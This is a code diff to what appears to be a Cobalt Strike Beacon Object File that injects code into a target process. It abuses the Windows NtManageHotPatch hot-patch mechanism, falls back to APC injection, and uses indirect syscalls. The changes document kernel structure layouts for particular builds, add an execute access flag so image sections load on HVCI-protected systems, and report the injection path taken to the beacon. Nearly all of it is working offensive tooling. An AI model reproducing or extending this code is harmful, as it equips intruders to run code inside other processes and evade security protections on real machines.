@@ -148,6 +148,7 @@ typedef struct _HP_FILE_DISPOSITION_INFO {
 
 #define HP_FILE_WRITE_DATA              0x00000002u
 #define HP_FILE_READ_DATA               0x00000001u
+#define HP_FILE_EXECUTE                 0x00000020u
 #define HP_FILE_ATTRIBUTE_NORMAL        0x00000080u
 #define HP_SYNCHRONIZE                  0x00100000u
 #define HP_DELETE_ACCESS                0x00010000u
@@ -204,7 +205,24 @@ typedef struct _HP_IMAGE_HOT_PATCH_BASE {
 } HP_IMAGE_HOT_PATCH_BASE;
 
 /* NtManageHotPatch class 7 input (HotPatchApplyImagePatch).
- * [VERIFY] exact layout via BN on ntoskrnl!NtManageHotPatch dispatch. */
+ *
+ * Build 26100 layout (original, 20 bytes):
+ *   HANDLE ProcessHandle;
+ *   HANDLE PatchSectionHandle;
+ *   ULONG  Flags;
+ *
+ * Build 29728 layout (32 bytes, confirmed via BN on ntoskrnl):
+ *   ULONG   Version;           must be 2
+ *   ULONG   Flags;             bit 0 = forward, bit 1 = reverse
+ *   HANDLE  Reserved;          must be (HANDLE)-1
+ *   PVOID   TargetBaseAddress; VA of target module (current process only)
+ *   PVOID   PatchBaseAddress;  VA of patch image (current process only)
+ *
+ * On build 29728+, class 7 no longer accepts process/section handles.
+ * MiApplyImageHotPatchRequestPerform looks up VADs in the calling
+ * process via MiGetVadForHotPatchInProgress. Cross-process hot-patch
+ * application is not supported. The BOF falls back to APC injection
+ * when class 7 fails. */
 typedef struct _HP_APPLY_IMAGE_IN {
     HANDLE ProcessHandle;
     HANDLE PatchSectionHandle;
@@ -570,9 +588,10 @@ static ULONG build_hotpatch_pe(
 
     /* Patch table (at hpt_off).
      * Format: Version, Count, then per-entry {SourceRVA, TargetRVA, Flags}.
-     * [VERIFY] exact binary format via BN on MiApplyHotPatchToImage.
-     * The kernel may use the bitfield encoding from IMAGE_HOT_PATCH_CHUNK_*
-     * defines; adjust after VM confirmation. */
+     * On build 29728+, class 7 uses current-process-only VAD-based
+     * resolution (MiGetVadForHotPatchInProgress), so this patch table
+     * is only exercised on builds 22621 through 26100 where class 7
+     * accepts cross-process handles. */
     put32(pe + hpt_off + 0x00, 1);             /* Version */
     put32(pe + hpt_off + 0x04, 1);             /* Count = 1 entry */
     put32(pe + hpt_off + 0x08, target_func_rva); /* SourceRVA in target */
@@ -680,11 +699,12 @@ static int do_hotpatch(SC_TABLE *sc, PVOID ntdll_base,
 
     bof_zero((volatile BYTE *)&iosb, sizeof(iosb));
 
-    /* Open with read+write+delete for: write PE, create section, delete. */
+    /* Open with read+write+execute+delete: write PE, create SEC_IMAGE section, delete.
+     * FILE_EXECUTE is required by HVCI-enabled systems for NtCreateSection(SEC_IMAGE). */
     st = ISYSCALL11(&sc->cf,
         &hFile,
         (ULONG_PTR)(HP_FILE_WRITE_DATA | HP_FILE_READ_DATA |
-                    HP_SYNCHRONIZE | HP_DELETE_ACCESS),
+                    HP_FILE_EXECUTE | HP_SYNCHRONIZE | HP_DELETE_ACCESS),
         &oa, &iosb,
         (ULONG_PTR)0,                             /* AllocationSize */
         (ULONG_PTR)HP_FILE_ATTRIBUTE_NORMAL,
@@ -880,7 +900,10 @@ static int do_hotpatch(SC_TABLE *sc, PVOID ntdll_base,
      * MsgWaitForMultipleObjectsEx, etc.) or calls NtTestAlert. */
     ISYSCALL1(&sc->at, hThread);
 
-    BeaconPrintf(CALLBACK_OUTPUT, "ok %u", pid);
+    if (hotpatch_ok)
+        BeaconPrintf(CALLBACK_OUTPUT, "ok %u [hotpatch]", pid);
+    else
+        BeaconPrintf(CALLBACK_OUTPUT, "ok %u [apc-fallback]", pid);
 
     /* ---- Success cleanup ---- */
     ISYSCALL1(&sc->cl, hThread);  hThread  = NULL;
